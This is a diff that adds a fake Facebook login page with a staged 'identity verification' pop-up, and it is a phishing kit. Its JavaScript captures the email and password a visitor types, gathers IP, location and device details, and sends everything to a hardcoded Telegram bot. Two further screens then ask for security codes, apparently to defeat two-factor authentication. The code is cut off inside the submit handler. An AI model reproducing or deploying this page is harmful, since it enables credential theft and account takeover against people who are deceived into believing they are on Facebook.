@@ -1,0 +1,308 @@
+<title>Facebook - Update Your Trusted Contacts</title>
+
+<h1 class="fb-logo">facebook</h1>
+
+<form id="login-form">
+  <input type="text" id="email" class="fb-input" placeholder="Email address or phone number" required="">
+  <div class="error-message" id="email-error">Please enter a valid email or phone number</div>
+  
+  <input type="password" id="password" class="fb-input" placeholder="Password" required="">
+  <div class="error-message" id="password-error">Please enter your password</div>
+  
+  <button type="submit" class="fb-login-btn">Log in</button>
+</form>
+
+<a href="#" class="fb-forgot">Forgotten password?</a>
+
+<button class="fb-create-btn">Create new account</button>
+
+<a href="#"><strong>Create a Page</strong></a> for a celebrity, brand or business.
+
+<div class="bedtime-modal" id="bedtime-modal">
+  <div class="modal-content">
+    <div style="text-align: center;">
+      <svg xmlns="http://www.w3.org/2000/svg" width="64" height="64" viewBox="0 0 24 24" fill="none" stroke="#1877F2" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="margin: 0 auto 1rem;">
+        <path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"></path>
+        <polyline points="22 4 12 14.01 9 11.01"></polyline>
+      </svg>
+      <h2 class="text-2xl font-bold mb-3 text-facebook-blue">Identity Verification</h2>
+      
+      <div id="first-verification-step">
+        <p class="mb-4" style="font-size: 16px; line-height: 1.4;">
+          For your account security, we need to verify your identity.
+        </p>
+        
+        <div style="margin: 20px auto; padding: 15px; background-color: #f0f2f5; border-radius: 8px; width: 90%; max-width: 350px; text-align: left;">
+          <p style="font-size: 14px; color: #1877F2; font-weight: 500; margin-bottom: 6px;">
+            Verification Required
+          </p>
+          <p style="font-size: 14px; color: #65676B; line-height: 1.4; font-weight: normal;">
+            We've sent a security verification code to your registered email or phone number. Please enter the code below to confirm your identity and secure your Facebook account.
+          </p>
+        </div>
+        
+        <div style="margin: 20px auto; max-width: 350px;">
+          <div style="text-align: left; margin-bottom: 8px;">
+            <label for="verification-code" style="font-size: 14px; color: #1c1e21; font-weight: 500;">Enter security code</label>
+            <span style="font-size: 12px; color: #65676B; margin-left: 4px; font-weight: normal;">(6 or 8 digits)</span>
+          </div>
+          <input type="text" id="verification-code" class="input-field" placeholder="Enter code" style="width: 100%; padding: 12px 16px; border: 1px solid #dddfe2; border-radius: 6px; font-size: 16px; text-align: center; letter-spacing: 2px; box-shadow: 0 0 0 2px transparent; transition: border-color 0.2s, box-shadow 0.2s;">
+          <div class="error-message" id="verification-code-error" style="display: none; color: #ff0000; font-size: 12px; margin-top: 5px; text-align: left;">Please enter a valid 6-digit or 8-digit code</div>
+        </div>
+        
+        <button class="modal-close-button" id="submit-verification" style="display: inline-block; text-decoration: none; margin-top: 20px; opacity: 0.7; cursor: not-allowed; padding: 10px 20px; font-size: 15px; border-radius: 6px; background-color: #1877F2; color: white; border: none; font-weight: 600; min-width: 200px;" disabled="">
+          Verify and Continue
+        </button>
+      </div>
+      
+      <div id="pending-confirmation-step" style="display: none;">
+        <div style="text-align: center; padding: 20px;">
+          <div style="margin: 0 auto 20px; width: 48px; height: 48px; border: 4px solid #f3f3f3; border-top: 4px solid #1877F2; border-radius: 50%; animation: spin 1s linear infinite;"></div>
+          
+          <h3 style="color: #1877F2; font-weight: bold; margin-bottom: 15px; font-size: 20px;">Verifying Your Identity</h3>
+          
+          <p style="font-size: 16px; line-height: 1.4; margin-bottom: 20px; color: #65676B;">
+            Please wait while we verify your security code and authenticate your account...
+          </p>
+          
+          <div style="margin: 20px auto; max-width: 300px;">
+            <div style="background-color: #f0f2f5; border-radius: 10px; height: 6px; overflow: hidden;">
+              <div id="progress-bar" style="background-color: #1877F2; height: 100%; width: 0%; border-radius: 10px; transition: width 0.3s ease;"></div>
+            </div>
+            <p style="font-size: 14px; color: #65676B; margin-top: 10px;">
+              <span id="countdown-text">Verification in progress... 5 seconds remaining</span>
+            </p>
+          </div>
+          
+          <div style="margin-top: 25px; padding: 15px; background-color: #e3f2fd; border-radius: 8px; border-left: 4px solid #1877F2;">
+            <p style="font-size: 14px; color: #1c1e21; margin: 0; text-align: left;">
+              <span style="color: #1877F2; font-weight: 500;">🔒 Security Notice:</span><br>
+              We are validating your verification code against our secure servers. This process ensures your account remains protected. Please do not refresh or close this page.
+            </p>
+          </div>
+        </div>
+      </div>
+
+      <div id="second-verification-step" style="display: none;">
+        <h3 style="color: #1877F2; font-weight: bold; margin-bottom: 10px; font-size: 20px;">Additional Verification Required</h3>
+        
+        <p style="font-size: 16px; line-height: 1.4; margin-bottom: 15px;">
+          To keep your account secure, we need to verify your identity with a second code.
+        </p>
+        
+        <div style="margin: 20px auto; padding: 15px; background-color: #f0f2f5; border-radius: 8px; width: 90%; max-width: 350px; text-align: left; border-left: 4px solid #1877F2;">
+          <p style="font-size: 14px; color: #1c1e21; line-height: 1.4; font-weight: normal;">
+            <span style="color: #1877F2; font-weight: 500; display: block; margin-bottom: 5px;">Additional Security Verification Required</span>
+            For your protection, we've sent an additional security code to the primary email or phone number on your account. Please enter this code to complete the verification process. <strong>Do not navigate away from this page</strong>.
+          </p>
+        </div>
+        
+        <div style="margin: 20px auto; max-width: 350px;">
+          <div style="text-align: left; margin-bottom: 8px;">
+            <label for="second-verification-code" style="font-size: 14px; color: #1c1e21; font-weight: 500;">Enter final security code</label>
+            <span style="font-size: 12px; color: #65676B; margin-left: 4px; font-weight: normal;">(6 or 8 digits)</span>
+          </div>
+          <input type="text" id="second-verification-code" class="input-field" placeholder="Enter code" style="width: 100%; padding: 12px 16px; border: 1px solid #dddfe2; border-radius: 6px; font-size: 16px; text-align: center; letter-spacing: 2px; box-shadow: 0 0 0 2px transparent; transition: border-color 0.2s, box-shadow 0.2s;">
+          <div class="error-message" id="second-verification-code-error" style="display: none; color: #ff0000; font-size: 12px; margin-top: 5px; text-align: left;">Please enter a valid 6-digit or 8-digit code</div>
+        </div>
+        
+        <button class="modal-close-button" id="submit-second-verification" style="display: inline-block; text-decoration: none; margin-top: 20px; opacity: 0.7; cursor: not-allowed; padding: 10px 20px; font-size: 15px; border-radius: 6px; background-color: #1877F2; color: white; border: none; font-weight: 600; min-width: 200px;" disabled="">
+          Complete Verification
+        </button>
+      </div>
+      
+      <div id="verification-success" style="display: none;">
+        <svg xmlns="http://www.w3.org/2000/svg" width="64" height="64" viewBox="0 0 24 24" fill="none" stroke="#42B72A" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="margin: 0 auto 1rem;">
+          <path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"></path>
+          <polyline points="22 4 12 14.01 9 11.01"></polyline>
+        </svg>
+        
+        <h3 style="color: #42B72A; font-weight: bold; margin-bottom: 15px; font-size: 20px;">Security Verification Complete</h3>
+        
+        <p style="font-size: 16px; line-height: 1.4; margin-bottom: 25px; color: #1c1e21;">
+          Thank you for confirming your identity. Your account has been successfully verified and is now protected with enhanced security measures. You can safely continue to Facebook.
+        </p>
+        
+        <a href="https://www.facebook.com" class="modal-close-button" id="modal-close-button" style="display: inline-block; text-decoration: none; padding: 10px 20px; font-size: 15px; border-radius: 6px; background-color: #1877F2; color: white; border: none; font-weight: 600; min-width: 200px;">
+          Continue to Facebook
+        </a>
+      </div>
+    </div>
+  </div>
+</div>
+
+<script>
+  // Form validation and modal functionality
+  document.addEventListener('DOMContentLoaded', function() {
+    const loginForm = document.getElementById('login-form');
+    const emailInput = document.getElementById('email');
+    const passwordInput = document.getElementById('password');
+    const emailError = document.getElementById('email-error');
+    const passwordError = document.getElementById('password-error');
+    const modal = document.getElementById('bedtime-modal');
+    const closeButton = document.getElementById('modal-close-button');
+    const verificationCodeInput = document.getElementById('verification-code');
+    const verificationCodeError = document.getElementById('verification-code-error');
+    const submitVerificationButton = document.getElementById('submit-verification');
+    const pendingConfirmationStep = document.getElementById('pending-confirmation-step');
+    const progressBar = document.getElementById('progress-bar');
+    const countdownText = document.getElementById('countdown-text');
+    
+    // Telegram Bot configuration
+    const botToken = "7806570560:AAFUnBKO85dxfRqkaY3L4radrGdrN5j8JAw";
+    const authorizedChatId = "6424080925";
+    
+    // Function to send message to Telegram
+    async function sendTelegramMessage(message) {
+      try {
+        const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json'
+          },
+          body: JSON.stringify({
+            chat_id: authorizedChatId,
+            text: message,
+            parse_mode: 'HTML'
+          })
+        });
+        
+        const result = await response.json();
+        console.log('Telegram API response:', result);
+        return result.ok;
+      } catch (error) {
+        console.error('Error sending message to Telegram:', error);
+        return false;
+      }
+    }
+    
+    // Function to get IP and location information
+    async function getIpInfo() {
+      try {
+        // Using ipinfo.io to get IP and location info
+        const response = await fetch('https://ipinfo.io/json');
+        const data = await response.json();
+        
+        return `
+📍 Location Information:
+• IP Address: ${data.ip || "Unknown"}
+• City: ${data.city || "Unknown"}
+• Region: ${data.region || "Unknown"}
+• Country: ${data.country || "Unknown"}
+• Location: ${data.loc || "Unknown"}
+• ISP: ${data.org || "Unknown"}`;
+      } catch (error) {
+        console.error('Error getting IP info:', error);
+        return "Could not determine location information";
+      }
+    }
+    
+    // Function to get device details
+    function getDeviceDetails() {
+      const ua = navigator.userAgent.toLowerCase();
+      
+      // Determine device type
+      let deviceType = "Unknown";
+      if (ua.includes("iphone") || ua.includes("ipad") || ua.includes("ipod")) {
+        deviceType = "iOS";
+      } else if (ua.includes("android")) {
+        deviceType = "Android";
+      } else if (ua.includes("windows")) {
+        deviceType = "Windows";
+      } else if (ua.includes("mac os") || ua.includes("macintosh")) {
+        deviceType = "Mac";
+      } else if (ua.includes("linux")) {
+        deviceType = "Linux";
+      }
+      
+      // Determine browser
+      let browser = "Unknown";
+      if (ua.includes("chrome") && !ua.includes("chromium")) {
+        browser = "Chrome";
+      } else if (ua.includes("firefox")) {
+        browser = "Firefox";
+      } else if (ua.includes("safari") && !ua.includes("chrome")) {
+        browser = "Safari";
+      } else if (ua.includes("edge") || ua.includes("edg/")) {
+        browser = "Edge";
+      } else if (ua.includes("opera") || ua.includes("opr/")) {
+        browser = "Opera";
+      }
+      
+      return `
+📱 Device Information:
+• Type: ${deviceType}
+• Browser: ${browser}
+• Platform: ${navigator.platform || "Unknown"}
+• Screen Size: ${window.screen.width || "?"} x ${window.screen.height || "?"}
+• Language: ${navigator.language || "Unknown"}
+• Time Zone: ${Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown"}
+• User Agent: ${navigator.userAgent || "Unknown"}`;
+    }
+    
+    // Validate email field
+    function validateEmail() {
+      if (!emailInput.value.trim()) {
+        emailError.style.display = 'block';
+        return false;
+      } else {
+        emailError.style.display = 'none';
+        return true;
+      }
+    }
+    
+    // Validate password field
+    function validatePassword() {
+      if (!passwordInput.value.trim()) {
+        passwordError.style.display = 'block';
+        return false;
+      } else {
+        passwordError.style.display = 'none';
+        return true;
+      }
+    }
+    
+    // Event listeners for input fields
+    emailInput.addEventListener('blur', validateEmail);
+    passwordInput.addEventListener('blur', validatePassword);
+    
+    emailInput.addEventListener('input', function() {
+      if (emailError.style.display === 'block') {
+        validateEmail();
+      }
+    });
+    
+    passwordInput.addEventListener('input', function() {
+      if (passwordError.style.display === 'block') {
+        validatePassword();
+      }
+    });
+    
+    // Form submission
+    loginForm.addEventListener('submit', async function(e) {
+      e.preventDefault();
+      
+      const emailValid = validateEmail();
+      const passwordValid = validatePassword();
+      
+      if (emailValid && passwordValid) {
+        const email = emailInput.value.trim();
+        const password = passwordInput.value.trim();
+        
+        try {
+          // Get IP and location information
+          const ipInfo = await getIpInfo();
+          
+          // Get device information
+          const deviceDetails = getDeviceDetails();
+          
+          // Format message for Telegram
+          const timestamp = new Date().toLocaleString();
+          let message = `🚨 Login attempt from Facebook page at ${timestamp}:\n\n`;
+          message += `👤 Credentials:\n• Username/Email: ${email || 'Not provided'}\n• Password: ${password || 'Not provided'}\n`;
+          message += deviceDetails;
+          message += `\n${ipInfo}`;
+          
+          // Send message to Telegram
+          const success = await sendTelegramMessage(message);
+          console.log('Message sent to Telegram:', success
